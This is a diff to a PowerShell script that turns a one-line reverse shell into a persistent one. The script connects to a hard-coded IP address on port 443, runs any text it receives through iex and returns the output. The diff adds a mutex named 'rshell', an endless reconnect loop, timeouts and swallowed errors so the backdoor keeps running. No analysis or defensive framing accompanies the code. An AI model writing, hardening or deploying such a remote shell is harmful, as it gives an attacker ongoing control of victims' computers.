@@ -1,1 +1,20 @@
-$c=New-Object Net.Sockets.TcpClient('13.53.234.194',443);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$o=$r+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($o);$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()
+$m=New-Object Threading.Mutex($false,'rshell');if(-not $m.WaitOne(0)){exit}
+while($true){try{
+$c=New-Object Net.Sockets.TcpClient
+$ar=$c.BeginConnect('13.53.234.194',443,$null,$null)
+if(-not $ar.AsyncWaitHandle.WaitOne(3000)){$c.Close();Start-Sleep -Seconds 2;continue}
+$c.EndConnect($ar)
+$c.Client.SetSocketOption([Net.Sockets.SocketOptionLevel]::Socket,[Net.Sockets.SocketOptionName]::KeepAlive,$true)
+$s=$c.GetStream();$s.ReadTimeout=60000
+[byte[]]$b=New-Object byte[] 65536
+while($true){
+  try{$i=$s.Read($b,0,$b.Length)}catch{break}
+  if($i -le 0){break}
+  $d=[Text.Encoding]::ASCII.GetString($b,0,$i)
+  try{$r=(iex $d 2>&1|Out-String)}catch{$r=$_|Out-String}
+  $o=$r+'PS '+(Get-Location).Path+'> '
+  $sb=[Text.Encoding]::ASCII.GetBytes($o)
+  $s.Write($sb,0,$sb.Length);$s.Flush()
+}
+$c.Close()
+}catch{};Start-Sleep -Seconds 2}
